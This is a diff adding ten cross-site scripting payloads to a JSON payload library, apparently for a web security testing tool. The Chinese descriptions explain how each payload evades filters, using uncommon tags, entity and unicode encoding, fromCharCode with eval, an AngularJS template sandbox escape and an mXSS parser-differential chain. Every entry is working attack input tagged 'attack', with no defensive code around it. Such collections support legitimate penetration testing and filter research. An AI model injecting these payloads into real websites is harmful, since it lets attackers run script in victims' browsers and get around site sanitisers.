@@ -465,6 +465,152 @@
       "vars": [],
       "risk": "attack",
       "source": "公开靶场练习"
+    },
+    {
+      "id": "xss-video-source",
+      "title": "video source onerror",
+      "category": "标签变体",
+      "code": "<video><source onerror=alert(1)></video>",
+      "desc": "source 标签加载失败触发 onerror，适合 innerHTML 注入且 img 被过滤的场景。",
+      "tags": [
+        "xss",
+        "html5"
+      ],
+      "vars": [],
+      "risk": "attack",
+      "source": "PayloadsAllTheThings"
+    },
+    {
+      "id": "xss-marquee-onstart",
+      "title": "marquee onstart",
+      "category": "标签变体",
+      "code": "<marquee onstart=alert(1)>",
+      "desc": "冷门标签，部分过滤规则只覆盖 img、svg、script，未覆盖 marquee 事件。",
+      "tags": [
+        "xss",
+        "event"
+      ],
+      "vars": [],
+      "risk": "attack",
+      "source": "PayloadsAllTheThings"
+    },
+    {
+      "id": "xss-meta-refresh",
+      "title": "meta refresh 跳转伪协议",
+      "category": "标签变体",
+      "code": "<meta http-equiv=\"refresh\" content=\"0;url=javascript:alert(1)\">",
+      "desc": "可注入 head 或允许 meta 标签时使用，不依赖事件属性。",
+      "tags": [
+        "xss",
+        "meta"
+      ],
+      "vars": [],
+      "risk": "attack",
+      "source": "PayloadsAllTheThings"
+    },
+    {
+      "id": "xss-img-slash",
+      "title": "斜杠替代空格",
+      "category": "事件绕过",
+      "code": "<img/src=x onerror=alert(1)>",
+      "desc": "用斜杠分隔标签名与属性，绕过对空格和换行的过滤。",
+      "tags": [
+        "xss",
+        "bypass"
+      ],
+      "vars": [],
+      "risk": "attack",
+      "source": "PayloadsAllTheThings"
+    },
+    {
+      "id": "xss-entity-hex",
+      "title": "十六进制 HTML 实体",
+      "category": "编码与混淆",
+      "code": "<img src=x onerror=&#x61;&#x6c;&#x65;&#x72;&#x74;(1)>",
+      "desc": "函数名用十六进制实体表示，浏览器解码后正常执行，绕过明文关键字匹配。",
+      "tags": [
+        "xss",
+        "encode"
+      ],
+      "vars": [],
+      "risk": "attack",
+      "source": "PayloadsAllTheThings"
+    },
+    {
+      "id": "xss-js-unicode-escape",
+      "title": "JS Unicode 标识符转义",
+      "category": "编码与混淆",
+      "code": "<script>\\u0061lert(document.domain)</script>",
+      "desc": "JavaScript 允许在标识符中使用 Unicode 转义，解码后即 alert，绕过对 alert 的匹配。",
+      "tags": [
+        "xss",
+        "js",
+        "encode"
+      ],
+      "vars": [],
+      "risk": "attack",
+      "source": "PayloadsAllTheThings"
+    },
+    {
+      "id": "xss-js-fromcharcode",
+      "title": "String.fromCharCode 还原",
+      "category": "编码与混淆",
+      "code": "<script>eval(String.fromCharCode(97,108,101,114,116,40,49,41))</script>",
+      "desc": "整段代码用字符编码还原，源码中不出现任何敏感函数名。",
+      "tags": [
+        "xss",
+        "js",
+        "encode"
+      ],
+      "vars": [],
+      "risk": "attack",
+      "source": "PayloadsAllTheThings"
+    },
+    {
+      "id": "xss-dom-angular",
+      "title": "AngularJS 表达式注入",
+      "category": "DOM 场景",
+      "code": "{{constructor.constructor('alert(1)')()}}",
+      "desc": "旧版 AngularJS 模板沙箱逃逸，前端把用户输入当模板渲染时触发；花括号为模板语法，不参与变量替换。",
+      "tags": [
+        "xss",
+        "dom",
+        "angular"
+      ],
+      "vars": [],
+      "literalBraces": true,
+      "risk": "attack",
+      "source": "PortSwigger"
+    },
+    {
+      "id": "xss-mxss-math",
+      "title": "mXSS 变形标签链",
+      "category": "过滤绕过",
+      "code": "<math><mtext><table><mglyph><style><img src=x onerror=alert(1)>",
+      "desc": "利用浏览器与清洗库解析差异，经过一次序列化后重新变形出可执行标签。",
+      "tags": [
+        "xss",
+        "mxss",
+        "bypass"
+      ],
+      "vars": [],
+      "risk": "attack",
+      "source": "PortSwigger"
+    },
+    {
+      "id": "xss-js-template-inject",
+      "title": "模板字符串插值",
+      "category": "JS 输出",
+      "code": "`${alert(1)}`",
+      "desc": "输出点落在模板字符串内部时，直接插值即可执行，不需要闭合引号。",
+      "tags": [
+        "xss",
+        "js",
+        "template"
+      ],
+      "vars": [],
+      "risk": "attack",
+      "source": "PayloadsAllTheThings"
     }
   ]
 }
